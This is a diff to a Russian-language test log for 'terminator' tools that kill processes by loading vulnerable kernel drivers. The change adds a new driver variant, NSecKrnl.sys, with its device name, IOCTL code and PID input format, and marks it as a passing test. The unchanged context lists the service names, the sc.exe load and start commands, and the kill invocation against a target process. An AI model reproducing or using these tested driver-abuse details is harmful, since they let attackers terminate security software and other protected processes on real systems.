@@ -13,6 +13,7 @@
 | `terminator_GoFly64.exe` | `GoFly64.sys` | `\\.\GoFly` | PASS ×2 |
 | `terminator_PoisonX.exe` | `PoisonX.sys` | `\\.\{F8284233-48F4-4680-ADDD-F8284233}` | PASS ×2 |
 | `terminator_wsftprm.exe` | `wsftprm.sys` | `\\.\Warsaw_PM` | PASS (run4) |
+| `terminator_NSecKrnl.exe` | `NSecKrnl.sys` | `\\.\NSecKrnl`, IOCTL `0x2248E0` (QWORD PID; драйвер всегда возвращает `STATUS_UNSUCCESSFUL` → Error 31 в логе — это норма, килл выполняется) | PASS (run5, 12.12.2026) |
 
 Всё работает по одной схеме: драйвер грузится как сервис → `CreateFileW(device)` →
 `DeviceIoControl(IOCTL_KILL, PID)`.
@@ -33,7 +34,7 @@ sc.exe start kvcore
 terminator_kvcore.exe -proc victim.exe
 ```
 
-Прочие сервисные имена: `Alinubx`, `DCRCVDrv`, `eb`, `GoFly64`, `PoisonX`, `wsftprm`
+Прочие сервисные имена: `Alinubx`, `DCRCVDrv`, `eb`, `GoFly64`, `PoisonX`, `wsftprm`, `NSecKrnl`
 (имя сервиса = имя варианта).
 
 После теста: `sc.exe stop <svc> && sc.exe delete <svc>`.
